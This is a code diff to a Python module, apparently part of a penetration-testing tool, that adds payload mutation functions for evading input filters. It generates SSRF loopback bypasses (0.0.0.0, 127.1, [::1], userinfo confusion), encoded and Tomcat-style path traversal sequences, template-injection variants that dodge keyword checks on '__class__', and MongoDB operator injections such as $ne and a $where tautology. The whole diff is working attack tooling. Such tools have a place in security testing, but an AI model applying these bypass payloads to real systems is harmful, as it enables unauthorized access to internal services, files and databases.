@@ -290,6 +290,37 @@ def _mutate_ssrf(payload: str) -> list[dict[str, str]]:
                 "description": "Appends nip.io wildcard DNS hostname resolving back to target IP.",
             }
         )
+        if ip == "127.0.0.1":
+            variants.append(
+                {
+                    "technique": "zero_ip_loopback",
+                    "payload": payload.replace("127.0.0.1", "0.0.0.0"),
+                    "description": "Bypasses loopback regex using 0.0.0.0 routing to localhost.",
+                }
+            )
+            variants.append(
+                {
+                    "technique": "short_ip_loopback",
+                    "payload": payload.replace("127.0.0.1", "127.1"),
+                    "description": "Uses short-form loopback notation 127.1 parsed as 127.0.0.1.",
+                }
+            )
+            variants.append(
+                {
+                    "technique": "ipv6_localhost",
+                    "payload": payload.replace("127.0.0.1", "[::1]"),
+                    "description": "Uses IPv6 localhost literal [::1] to bypass IPv4 IP filters.",
+                }
+            )
+            variants.append(
+                {
+                    "technique": "userinfo_confusion",
+                    "payload": payload.replace("127.0.0.1", "expected-host.com@127.0.0.1"),
+                    "description": (
+                        "Injects expected domain as userinfo to trick prefix/domain parsers."
+                    ),
+                }
+            )
     return variants
 
 
@@ -441,7 +472,132 @@ def _mutate_path_traversal(payload: str) -> list[dict[str, str]]:
         }
     )
 
+    # 5. Encoded dot segments
+    encoded_dots = payload.replace("../", "%2e%2e/").replace("..\\", "%2e%2e\\")
+    variants.append(
+        {
+            "technique": "encoded_dots",
+            "payload": encoded_dots,
+            "description": "URL-encodes dots (%2e%2e/) to bypass string-matching regexes.",
+        }
+    )
+
+    # 6. Full double-encoding of dots and slashes
+    full_double = payload.replace("../", "%252e%252e%252f")
+    variants.append(
+        {
+            "technique": "full_double_encoding",
+            "payload": full_double,
+            "description": (
+                "Double encodes both dots and slashes (%252e%252e%252f) for multi-tier proxies."
+            ),
+        }
+    )
+
+    # 7. Semicolon matrix parameter delimiter (Tomcat / Spring Boot)
+    semicolon_delim = payload.replace("../", "..;/")
+    variants.append(
+        {
+            "technique": "semicolon_matrix_delimiter",
+            "payload": semicolon_delim,
+            "description": (
+                "Injects semicolon matrix delimiter (..;/) targeting Spring/Tomcat normalization."
+            ),
+        }
+    )
+
     return variants
+
+
+def _mutate_ssti(payload: str) -> list[dict[str, str]]:
+    variants: list[dict[str, str]] = []
+
+    # 1. Syntax dialect conversion
+    raw_inner = re.sub(r"^[${#<%\s]+|[}%>\s]+$", "", payload)
+    variants.append(
+        {
+            "technique": "jinja_twig_syntax",
+            "payload": f"{{{{{raw_inner}}}}}",
+            "description": "Wraps expression in Jinja2 / Twig / Nunjucks double-brace syntax.",
+        }
+    )
+    variants.append(
+        {
+            "technique": "mako_freemarker_syntax",
+            "payload": f"${{{raw_inner}}}",
+            "description": "Wraps expression in Mako / FreeMarker / Spring EL dollar-brace syntax.",
+        }
+    )
+    variants.append(
+        {
+            "technique": "ruby_erb_syntax",
+            "payload": f"<%= {raw_inner} %>",
+            "description": "Wraps expression in Ruby ERB / EJS tag syntax.",
+        }
+    )
+
+    # 2. Jinja2 attribute access evasion via attr() or dictionary indexing
+    if "." in payload:
+        attr_payload = re.sub(r"\.([a-zA-Z0-9_]+)", r"['\1']", payload)
+        variants.append(
+            {
+                "technique": "bracket_attribute_access",
+                "payload": attr_payload,
+                "description": "Replaces dot attribute syntax with dictionary bracket indexing.",
+            }
+        )
+        pipe_attr_payload = re.sub(r"\.([a-zA-Z0-9_]+)", r"|attr('\1')", payload)
+        variants.append(
+            {
+                "technique": "pipe_attr_filter",
+                "payload": pipe_attr_payload,
+                "description": "Replaces dot attribute syntax with Jinja2 |attr() pipeline filter.",
+            }
+        )
+
+    # 3. String concatenation for keyword evasion (e.g. '__class__')
+    if "__" in payload:
+        concat_payload = payload.replace("'__class__'", "('__'+'class__')")
+        concat_payload = concat_payload.replace('"__class__"', '("__"+"class__")')
+        concat_payload = concat_payload.replace(".__class__", "['__'+'class__']")
+        if concat_payload != payload:
+            variants.append(
+                {
+                    "technique": "string_concatenation",
+                    "payload": concat_payload,
+                    "description": (
+                        "Splits sensitive magic attributes via string concatenation operators."
+                    ),
+                }
+            )
+
+    return variants
+
+
+def _mutate_nosql(payload: str) -> list[dict[str, str]]:
+    probe_val = payload or "__nonexistent__"
+    return [
+        {
+            "technique": "nosql_not_equal",
+            "payload": f'{{"$ne": "{probe_val}_nonexistent"}}',
+            "description": "Injects MongoDB $ne operator to bypass equality matching.",
+        },
+        {
+            "technique": "nosql_greater_than",
+            "payload": '{"$gt": ""}',
+            "description": "Injects MongoDB $gt operator matching any non-empty string value.",
+        },
+        {
+            "technique": "php_nosql_bracket_array",
+            "payload": f"[$ne]={probe_val}",
+            "description": "Uses PHP bracket notation to deserialize into NoSQL operator array.",
+        },
+        {
+            "technique": "nosql_where_tautology",
+            "payload": "true, $where: '1 == 1'",
+            "description": "Injects JavaScript $where clause tautology for MongoDB query evasion.",
+        },
+    ]
 
 
 _DISPATCH = {
@@ -458,6 +614,10 @@ _DISPATCH = {
     "path_traversal": _mutate_path_traversal,
     "lfi": _mutate_path_traversal,
     "directory_traversal": _mutate_path_traversal,
+    "ssti": _mutate_ssti,
+    "template_injection": _mutate_ssti,
+    "nosql": _mutate_nosql,
+    "nosql_injection": _mutate_nosql,
 }
 
 
